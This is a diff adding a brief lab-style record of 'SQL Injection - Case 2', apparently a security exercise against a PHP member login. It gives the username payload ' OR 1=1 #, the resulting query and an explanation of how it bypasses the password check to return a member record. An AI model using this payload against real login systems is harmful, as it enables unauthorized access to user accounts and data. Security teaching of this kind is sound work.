@@ -1,0 +1,19 @@
+
+SQL Injection - Case 2
+
+Purpose:
+Display the first member record without knowing the username or password.
+
+Username Payload:
+' OR 1=1 #
+
+Password:
+anything123
+
+Result:
+Successful. The SQL injection returned the member records, and the PHP program displayed the first record, Ray Smith.
+
+Generated SQL Query:
+SELECT * FROM memberPW WHERE UserName = '' OR 1=1 #' AND PassWord = SHA1('anything123')
+
+The OR 1=1 condition is always true, allowing the query to return records. The # character comments out the password condition.
